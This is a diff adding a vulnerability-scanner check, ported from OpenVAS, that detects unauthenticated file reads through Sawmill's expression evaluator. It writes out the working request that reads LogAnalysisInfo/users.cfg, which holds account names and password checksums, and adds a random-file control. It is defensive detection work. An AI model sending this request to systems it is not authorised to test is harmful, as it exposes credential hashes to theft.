@@ -1,0 +1,97 @@
+# Sawmill — users.cfg read through the expression evaluator (file read)
+#
+# The Sawmill web interface evaluates the exp parameter of its "ee" action without authentication, and the
+# expression language can read files of the installation: error(read_file('LogAnalysisInfo/users.cfg')) returns
+# the user configuration file, which holds the account names (root_admin) and their password checksums.
+#
+# Detection (QoD 75, read-only):
+#   1. GET /?a=ee&exp=error(read_file(%27LogAnalysisInfo/users.cfg%27)) must answer 200 with root_admin,
+#      password_checksum, users and username in the page.
+#   2. Control: the same request reading a random file name must not show those markers, so a server that
+#      answers every request with the same page is discarded.
+# The reply is never copied into the finding: it holds password checksums.
+#
+# Ported from OpenVAS/Greenbone NVT 2010/gb_sawmill_44292.nasl (GPL-2.0-only).
+# Improvement over the NASL: HTTP 200 required and random-file control.
+uid: 5f0c2a4e-7d1b-4f3a-9c68-2b7e1d4a8c93
+name: "Sawmill users.cfg disclosure through the expression evaluator"
+description: |
+  The Sawmill web interface evaluates expressions given in the exp parameter of its "ee" action without
+  requiring a login, and the expression language can read files, so the configuration file
+  LogAnalysisInfo/users.cfg, which holds the account names and password checksums, can be read by anyone who
+  can reach the interface.
+
+  This check requests /?a=ee&exp=error(read_file('LogAnalysisInfo/users.cfg')) and requires an HTTP 200 reply
+  showing root_admin, password_checksum, users and username. The same request for a random file name must not
+  show them, so a server that answers every request with the same page is not reported. The file content is
+  not stored in the finding.
+cves: []
+severity: critical
+category: file-read
+confidence_base: 0.30
+tags: [sawmill, file-read, information-disclosure, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  # OpenVAS/Greenbone NASL 2010/gb_sawmill_44292.nasl (GPL-2.0-only)
+  - "https://www.securityfocus.com/bid/44292"
+
+steps:
+  - id: init-probe
+    action: set_var
+    var_name: probe
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: read-users
+    action: http_request
+    method: GET
+    path: "/?a=ee&exp=error(read_file(%27LogAnalysisInfo/users.cfg%27))"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    store_as: probe
+
+  - id: ctl-name
+    action: script
+    store_as: ctl_name
+    code: '"noctis" + rand_hex(6)'
+
+  - id: control
+    action: http_request
+    method: GET
+    path: "/?a=ee&exp=error(read_file(%27LogAnalysisInfo/{{ctl_name}}.cfg%27))"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    condition: "probe.status > 0"
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      let shown = |r| r.status == 200 && type_of(r.body) == "string"
+        && stridx(r.body, "root_admin") >= 0 && stridx(r.body, "password_checksum") >= 0
+        && stridx(r.body, "users") >= 0 && stridx(r.body, "username") >= 0;
+      #{ ok: probe.status > 0 && ctl.status > 0 && shown.call(probe) && !shown.call(ctl) }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "Sawmill users.cfg disclosure through the expression evaluator"
+        description: "The Sawmill expression evaluator returned LogAnalysisInfo/users.cfg (account names and password checksums) for an unauthenticated request, while a request for a non-existent file did not: files of the installation can be read by anyone who can reach the interface."
+        remediation: "Update Sawmill to a release that fixes the expression evaluator, restrict access to its web interface, and change the passwords whose checksums were exposed."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET /?a=ee&exp=error(read_file('LogAnalysisInfo/users.cfg')) returned the user configuration file; a random non-existent file did not"
+      stop: true
